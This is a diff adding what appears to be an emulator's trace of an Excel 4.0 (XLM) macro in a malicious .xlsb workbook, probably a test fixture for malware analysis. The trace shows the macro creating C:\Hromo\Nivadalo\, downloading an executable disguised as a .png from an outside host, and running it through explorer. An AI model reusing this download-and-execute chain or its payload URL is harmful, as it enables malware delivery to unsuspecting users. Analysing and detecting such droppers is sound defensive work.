@@ -1,0 +1,15 @@
+DOC:document                                     , Load              , opened Excel binary workbook (.xlsb); container: OPC/OOXML ZIP package
+DOC:document                                     , Load              , XLM workbook loaded; entry point: 'Лист4'!A134
+DOC:document                                     , EmulationFlow     , XLM flow: exact; entrypoint: 'Лист4'!A134
+XLM:A804                                         , HostAction        , REGISTER(B801,B802,B803,B804,,A814,9)
+XLM:A805                                         , HostAction        , CALL("Kernel32","CreateDirectoryA","JCJ","C:\Hromo\",0)
+WINRT                                            , CallDLL           , kernel32.CreateDirectoryA(lpPathName="C:\Hromo\",lpSecurityAttributes=0x0) -> TRUE [FullEvaluation]
+XLM:A806                                         , HostAction        , CALL("Kernel32","CreateDirectoryA","JCJ","C:\Hromo\Nivadalo\",0)
+WINRT                                            , CallDLL           , kernel32.CreateDirectoryA(lpPathName="C:\Hromo\Nivadalo\",lpSecurityAttributes=0x0) -> TRUE [FullEvaluation]
+XLM:A807                                         , HostAction        , REGISTER(B817&B818&B819&B811,B817&B818&B819&B814&B815&B816,B805,B806,,A814,9)
+XLM:A808                                         , HostAction        , CALL("URLMon","URLDownloadToFileA","JJCCJJ",0,"http://home-delivery-cleaning.net/ecbmuibsl/7341010.png","C:\Hromo\Nivadalo\nosto.exe",1,0)
+WINRT                                            , CallDLL           , urlmon.URLDownloadToFileA(0,"http://home-delivery-cleaning.net/ecbmuibsl/7341010.png","C:\Hromo\Nivadalo\nosto.exe",1,0) -> 0 [PartialEvaluation]
+XLM:A809                                         , HostAction        , REGISTER(B817&B818&B819,B820&B821&B822&B823&B817&B818&B819,B812,B813,,A814,9)
+XLM:A810                                         , HostAction        , CALL("URL","OpenURL","JJCCCJ",0,"explorer","C:\Hromo\Nivadalo\nosto.exe",0,0)
+WINRT                                            , CallDLL           , url.OpenURL(0,"explorer","C:\Hromo\Nivadalo\nosto.exe",0,0) -> 0 [PartialEvaluation]
+XLM:A816                                         , End               , HALT()
